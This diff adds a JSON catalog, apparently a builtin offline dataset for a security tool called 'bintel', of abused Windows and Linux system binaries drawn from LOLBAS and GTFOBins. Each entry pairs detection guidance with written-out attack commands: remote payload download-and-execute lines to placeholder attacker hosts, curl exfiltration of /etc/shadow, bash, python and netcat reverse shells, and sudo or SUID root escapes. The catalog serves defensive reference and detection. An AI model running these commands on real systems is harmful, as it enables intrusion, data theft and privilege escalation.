@@ -1,0 +1,312 @@
+{
+  "schema_version": 1,
+  "source": "bintel-builtin",
+  "note": "Curated subset for offline demo. Run 'bintel update' to fetch the full catalogs from LOLBAS Project and GTFOBins.",
+  "binaries": [
+    {
+      "name": "wmic.exe",
+      "platform": "windows",
+      "categories": ["Execution", "Reconnaissance", "Defense Evasion"],
+      "attck": ["T1218.014"],
+      "summary": "Built-in Windows Management Instrumentation Command-line. Routinely abused for remote execution and code-from-URL via XSL transformation.",
+      "functions": [
+        {
+          "name": "Execute remote XSL payload",
+          "command": "wmic.exe os get /format:\"https://attacker.example/payload.xsl\"",
+          "notes": "/FORMAT downloads and renders an XSL stylesheet which can execute embedded JScript/VBScript. Classic AWL bypass."
+        },
+        {
+          "name": "Remote process execution",
+          "command": "wmic.exe /node:VICTIM /user:DOM\\user /password:P process call create \"cmd.exe /c calc\"",
+          "notes": "Lateral movement primitive. Spawned process is owned by the caller on the remote host."
+        },
+        {
+          "name": "AD enumeration",
+          "command": "wmic.exe useraccount list full",
+          "notes": "No PowerShell or ldapsearch needed; pulls local + domain accounts depending on context."
+        }
+      ],
+      "detection": "command-line contains '/format' with a URL, or '/node:' with credentials",
+      "resources": ["https://lolbas-project.github.io/lolbas/Binaries/Wmic/"]
+    },
+    {
+      "name": "certutil.exe",
+      "platform": "windows",
+      "categories": ["Download", "Decode", "Persistence"],
+      "attck": ["T1105", "T1140"],
+      "summary": "Windows certificate utility, abused as a URL downloader and base64 decoder. The most common 'living-off-the-land downloader' on Windows.",
+      "functions": [
+        {
+          "name": "Download remote payload",
+          "command": "certutil.exe -urlcache -split -f https://attacker/payload.exe payload.exe",
+          "notes": "Cached copy lands in %APPDATA%\\Microsoft\\Windows\\... even if you delete the working copy."
+        },
+        {
+          "name": "Decode base64-encoded binary",
+          "command": "certutil.exe -decode encoded.txt payload.exe",
+          "notes": "Often paired with -urlcache to stage and unpack a payload in two simple commands."
+        }
+      ],
+      "detection": "process command-line contains '-urlcache' or '-decode' from a non-IT user context",
+      "resources": ["https://lolbas-project.github.io/lolbas/Binaries/Certutil/"]
+    },
+    {
+      "name": "mshta.exe",
+      "platform": "windows",
+      "categories": ["Execution", "Defense Evasion"],
+      "attck": ["T1218.005"],
+      "summary": "Microsoft HTML Application Host. Executes JScript/VBScript embedded in HTA files or fetched from a URL. Bypasses many AWL configurations because mshta is signed.",
+      "functions": [
+        {
+          "name": "Execute remote HTA",
+          "command": "mshta.exe https://attacker/payload.hta",
+          "notes": "No local file required. Phishing payload of choice circa 2017-2021."
+        },
+        {
+          "name": "Inline JScript execution",
+          "command": "mshta.exe javascript:a=GetObject(\"script:https://attacker/p.sct\").Exec();close();",
+          "notes": "Pairs with scrobj.dll for scriptlet execution."
+        }
+      ],
+      "detection": "mshta.exe with a URL argument, or a 'javascript:' / 'vbscript:' protocol on the command line",
+      "resources": ["https://lolbas-project.github.io/lolbas/Binaries/Mshta/"]
+    },
+    {
+      "name": "regsvr32.exe",
+      "platform": "windows",
+      "categories": ["Execution", "Defense Evasion"],
+      "attck": ["T1218.010"],
+      "summary": "Registers/unregisters COM DLLs. The /i flag with a scrobj.dll URL produces the well-known 'Squiblydoo' AWL bypass.",
+      "functions": [
+        {
+          "name": "Squiblydoo: remote scriptlet execution",
+          "command": "regsvr32.exe /s /n /u /i:https://attacker/payload.sct scrobj.dll",
+          "notes": "Executes JScript/VBScript from a remote .sct without touching disk. Bypasses many AppLocker default rules."
+        }
+      ],
+      "detection": "regsvr32.exe command-line contains 'scrobj.dll' OR a URL in the /i: argument",
+      "resources": ["https://lolbas-project.github.io/lolbas/Binaries/Regsvr32/"]
+    },
+    {
+      "name": "rundll32.exe",
+      "platform": "windows",
+      "categories": ["Execution", "Defense Evasion"],
+      "attck": ["T1218.011"],
+      "summary": "Loads and runs exported functions from DLLs. Has many abuse modes including JavaScript execution and shellcode via embedded resources.",
+      "functions": [
+        {
+          "name": "Inline JavaScript execution",
+          "command": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();new%20ActiveXObject(\"WScript.Shell\").Run(\"calc\");",
+          "notes": "Abuses mshtml's RunHTMLApplication entry point. Detection signal: rundll32 with 'javascript:' on the command line."
+        },
+        {
+          "name": "Execute remote DLL",
+          "command": "rundll32.exe \\\\attacker\\share\\evil.dll,EntryPoint",
+          "notes": "SMB-loaded DLL execution. Network indicator: SMB connection from rundll32 to external."
+        }
+      ],
+      "detection": "rundll32 with 'javascript:'/'vbscript:' protocol OR with a UNC path argument",
+      "resources": ["https://lolbas-project.github.io/lolbas/Binaries/Rundll32/"]
+    },
+    {
+      "name": "powershell.exe",
+      "platform": "windows",
+      "categories": ["Execution", "Download", "Defense Evasion"],
+      "attck": ["T1059.001", "T1105"],
+      "summary": "Windows PowerShell. The single most-abused binary in modern Windows intrusions. Use AMSI + Constrained Language Mode + ScriptBlock logging to make abuse loud.",
+      "functions": [
+        {
+          "name": "Base64 encoded one-liner",
+          "command": "powershell.exe -nop -w hidden -enc <base64>",
+          "notes": "-enc decodes a UTF-16LE base64 string. Look for the '-enc' flag with a long argument as a high-fidelity signal."
+        },
+        {
+          "name": "In-memory download cradle",
+          "command": "powershell.exe -c \"IEX (New-Object Net.WebClient).DownloadString('https://attacker/p.ps1')\"",
+          "notes": "Classic Invoke-Expression download cradle. AMSI catches most modern variants."
+        }
+      ],
+      "detection": "powershell with -enc / -encodedcommand / IEX / DownloadString / FromBase64String on the command line",
+      "resources": ["https://lolbas-project.github.io/lolbas/Binaries/Powershell/"]
+    },
+    {
+      "name": "msbuild.exe",
+      "platform": "windows",
+      "categories": ["Execution", "Defense Evasion", "AWL Bypass"],
+      "attck": ["T1127.001"],
+      "summary": "Microsoft Build Engine. Executes C# inline tasks defined in a .csproj XML file. A signed Microsoft binary that compiles and runs arbitrary code.",
+      "functions": [
+        {
+          "name": "Execute inline C# task",
+          "command": "msbuild.exe pwn.csproj",
+          "notes": "The csproj contains <Task><Code Type='Class' Language='cs'>...</Code></Task> with attacker C#. No compilation step required by the attacker."
+        }
+      ],
+      "detection": "msbuild.exe spawned by a non-developer user, especially with a project file in %TEMP% or a user-writable path",
+      "resources": ["https://lolbas-project.github.io/lolbas/Binaries/Msbuild/"]
+    },
+    {
+      "name": "bitsadmin.exe",
+      "platform": "windows",
+      "categories": ["Download", "Persistence"],
+      "attck": ["T1197", "T1105"],
+      "summary": "Background Intelligent Transfer Service admin tool. Used by Windows Update; abused for stealth downloads that survive reboots.",
+      "functions": [
+        {
+          "name": "Async download via BITS",
+          "command": "bitsadmin.exe /transfer job /download /priority high https://attacker/p.exe %TEMP%\\p.exe",
+          "notes": "Transfer queues persist across reboots. Useful for slow-and-quiet exfil or staging."
+        }
+      ],
+      "detection": "bitsadmin.exe spawning, OR BITS jobs whose RemoteURL is non-Microsoft (PowerShell: Get-BitsTransfer)",
+      "resources": ["https://lolbas-project.github.io/lolbas/Binaries/Bitsadmin/"]
+    },
+    {
+      "name": "bash",
+      "platform": "linux",
+      "categories": ["Shell", "Reverse Shell", "SUID"],
+      "attck": ["T1059.004"],
+      "summary": "Standard Unix shell. If bash has the SUID bit set (a misconfiguration), it is a trivial root escalation.",
+      "functions": [
+        {
+          "name": "Privilege escalation via SUID",
+          "command": "bash -p",
+          "notes": "-p preserves the effective UID. SUID-root bash => instant root shell."
+        },
+        {
+          "name": "Reverse shell",
+          "command": "bash -c 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1'",
+          "notes": "/dev/tcp is a bash built-in, no nc required. Single most-typed payload in CTFs."
+        }
+      ],
+      "detection": "outbound TCP from /usr/bin/bash to a non-listening internal host; SUID bash binary (find / -perm -4000 -name bash)",
+      "resources": ["https://gtfobins.github.io/gtfobins/bash/"]
+    },
+    {
+      "name": "find",
+      "platform": "linux",
+      "categories": ["SUID", "Sudo", "Command Execution"],
+      "attck": ["T1548.001"],
+      "summary": "GNU find. -exec can run arbitrary commands; if find runs as a privileged user via sudo or SUID, that becomes privilege escalation.",
+      "functions": [
+        {
+          "name": "Sudo escape via -exec",
+          "command": "sudo find . -exec /bin/sh \\; -quit",
+          "notes": "If 'sudo -l' shows NOPASSWD on find, this drops you into a root shell. -quit stops after the first match so you don't spawn 1000 shells."
+        },
+        {
+          "name": "SUID find -> shell",
+          "command": "find . -exec /bin/sh -p \\; -quit",
+          "notes": "Use -p to preserve effective UID when the shell starts."
+        }
+      ],
+      "detection": "auditd: execve of /bin/sh by /usr/bin/find with EUID=0",
+      "resources": ["https://gtfobins.github.io/gtfobins/find/"]
+    },
+    {
+      "name": "curl",
+      "platform": "linux",
+      "categories": ["Download", "Upload", "File Write"],
+      "attck": ["T1105"],
+      "summary": "URL transfer tool. Can both download payloads and exfiltrate files (with -F/-T) over HTTP/S/FTP/SCP/etc.",
+      "functions": [
+        {
+          "name": "Download and execute payload",
+          "command": "curl -sSfL https://attacker/payload.sh | bash",
+          "notes": "The 'pipe to bash' installer pattern, weaponized. Output of curl is never written to disk."
+        },
+        {
+          "name": "Exfiltrate file",
+          "command": "curl -F file=@/etc/shadow https://attacker/upload",
+          "notes": "Multipart form POST. Hard to distinguish from legitimate API calls without content inspection."
+        },
+        {
+          "name": "Read protected file (SUID curl)",
+          "command": "curl file:///etc/shadow",
+          "notes": "If curl is SUID-root, the file:// protocol reads as root."
+        }
+      ],
+      "detection": "curl process with -F/-T/--upload-file, OR outbound to non-allowlisted destinations from server workloads",
+      "resources": ["https://gtfobins.github.io/gtfobins/curl/"]
+    },
+    {
+      "name": "python3",
+      "platform": "linux",
+      "categories": ["Shell", "Reverse Shell", "SUID", "Sudo"],
+      "attck": ["T1059.006"],
+      "summary": "Python interpreter. SUID or sudo-allowed python is full root via os.system or a pty shell.",
+      "functions": [
+        {
+          "name": "Sudo escape via -c",
+          "command": "sudo python3 -c 'import os; os.system(\"/bin/sh\")'",
+          "notes": "Works for any sudo-allowed Python invocation that doesn't restrict -c."
+        },
+        {
+          "name": "PTY reverse shell",
+          "command": "python3 -c 'import socket,os,pty;s=socket.socket();s.connect((\"10.0.0.1\",4444));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn(\"/bin/sh\")'",
+          "notes": "Fully interactive TTY. The canonical Linux reverse shell when nc is unavailable."
+        }
+      ],
+      "detection": "python with socket+pty+dup2 in -c argument; auditd execve of /bin/sh by python with EUID=0",
+      "resources": ["https://gtfobins.github.io/gtfobins/python/"]
+    },
+    {
+      "name": "nc",
+      "platform": "linux",
+      "categories": ["Reverse Shell", "Bind Shell", "File Transfer"],
+      "attck": ["T1059.004", "T1071.001"],
+      "summary": "Netcat. The original 'TCP/IP swiss army knife'. Reverse shells, bind shells, file transfer. Two flavours: traditional and ncat (nmap).",
+      "functions": [
+        {
+          "name": "Reverse shell (traditional -e flag)",
+          "command": "nc -e /bin/sh 10.0.0.1 4444",
+          "notes": "-e is removed in many distros. Try ncat or the mkfifo workaround if not available."
+        },
+        {
+          "name": "Reverse shell (no -e, mkfifo)",
+          "command": "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc 10.0.0.1 4444 >/tmp/f",
+          "notes": "Universal: works on every nc variant. Often pasted into compromised webshells."
+        }
+      ],
+      "detection": "nc/ncat process with outbound TCP to a non-allowlisted address; presence of mkfifo + cat + nc in a process tree",
+      "resources": ["https://gtfobins.github.io/gtfobins/nc/"]
+    },
+    {
+      "name": "vim",
+      "platform": "linux",
+      "categories": ["Shell", "SUID", "Sudo", "File Read", "File Write"],
+      "attck": ["T1548.001"],
+      "summary": "Vim. ':!cmd' executes shell commands from inside the editor. Sudo-allowed or SUID vim => root.",
+      "functions": [
+        {
+          "name": "Sudo escape from inside vim",
+          "command": "sudo vim -c ':!/bin/sh'",
+          "notes": "Spawns /bin/sh as root immediately on launch."
+        },
+        {
+          "name": "Sudo escape via .vimrc payload",
+          "command": "echo 'silent! !/bin/sh' > ~/.vimrc; sudo vim",
+          "notes": "Useful when -c is filtered."
+        }
+      ],
+      "detection": "auditd execve of /bin/sh by /usr/bin/vim with EUID=0",
+      "resources": ["https://gtfobins.github.io/gtfobins/vim/"]
+    },
+    {
+      "name": "tar",
+      "platform": "linux",
+      "categories": ["Sudo", "SUID", "Command Execution"],
+      "attck": ["T1548.001"],
+      "summary": "GNU tar's --checkpoint-action can execute arbitrary commands as part of an archive operation. Surprising abuse vector.",
+      "functions": [
+        {
+          "name": "Sudo escape via checkpoint action",
+          "command": "sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
+          "notes": "Archive operation triggers /bin/sh as root after first checkpoint."
+        }
+      ],
+      "detection": "auditd execve of /bin/sh by /usr/bin/tar with EUID=0; command-line contains '--checkpoint-action'",
+      "resources": ["https://gtfobins.github.io/gtfobins/tar/"]
+    }
+  ]
+}
